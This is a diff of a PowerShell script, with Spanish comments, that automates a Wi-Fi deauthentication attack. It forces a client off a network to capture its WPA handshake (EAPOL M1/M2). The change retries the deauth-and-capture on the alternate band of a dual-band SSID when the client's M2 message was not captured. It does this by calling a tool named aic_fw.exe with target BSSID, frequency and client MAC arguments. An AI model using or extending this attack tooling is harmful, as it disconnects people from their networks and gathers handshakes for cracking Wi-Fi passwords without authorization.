@@ -151,15 +151,16 @@ try {
     }
 
     # Doble banda (2026-12-04): un cliente dual-band puede reasociarse a la OTRA
-    # banda del mismo SSID tras el deauth, donde esta captura no lo ve. Si la
-    # banda elegida no dio EAPOL y el llamador dio el BSSID alternativo, se
-    # intenta esa banda en la MISMA elevacion (un solo UAC).
+    # banda del mismo SSID tras el deauth, donde esta captura no lo ve, o su M2
+    # no se recibe en esta banda. Se reintenta la otra banda si NO se obtuvo el
+    # M2 del cliente (antes se exigia "0 EAPOL", y un M1 suelto ya lo saltaba).
     if ($Mode -eq 'capture' -and $AltBssid -and $AltFreq -gt 0) {
         $firstTxt = ($out | Out-String)
-        $hadEapol = ($firstTxt -match 'eapol=[1-9]') -or ($firstTxt -match 'EAPOL CAPTURADO') -or ($firstTxt -match 'm1=[1-9]')
-        if ($hadEapol) {
-            Log "alt-band: no se intenta (ya hubo EAPOL en la banda elegida)"
+        $hadPair = $firstTxt -match 'pair_client=1'
+        if ($hadPair) {
+            Log "alt-band: no se intenta (M1 y M2 del cliente observados; conversion pendiente)"
         } else {
+            Log "alt-band: sin M1+M2 del cliente en esta banda; se intenta $AltBssid @ $AltFreq MHz"
             $altPcapArg = if ($AltPcap) { $AltPcap } else { $Pcap }
             $altArgs = @('aic_deauth_client', $AltBssid, "$AltFreq", "$scanSecs", "$Count", "$obs", 'fixed', $clientArg, 'vifmac', "$Reason", $altPcapArg, $SsidHex)
             Log "running alt-band: aic_fw.exe $($altArgs -join ' ')"
